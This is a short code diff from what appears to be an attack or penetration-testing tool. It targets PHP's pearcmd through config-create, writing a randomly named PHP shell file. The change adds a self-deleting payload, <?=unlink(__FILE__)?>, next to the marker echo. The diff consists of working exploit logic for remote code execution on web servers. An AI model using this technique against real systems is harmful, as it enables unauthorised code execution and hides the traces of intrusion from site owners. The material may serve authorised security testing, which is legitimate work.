@@ -262,7 +262,7 @@ class PearcmdTechnique(BaseTechnique):
         shell_name = f'bttea_{random_string()}.php'
         # Use <?= short echo tag — no whitespace needed after the
         # opening tag, so no %0A (which PHP argv does NOT url-decode).
-        php_code_url = f'<?="{marker}"?>'
+        php_code_url = f'<?="{marker}"?><?=unlink(__FILE__)?>'
 
         self.logger.info(
             "attempting pearcmd config-create exploitation "
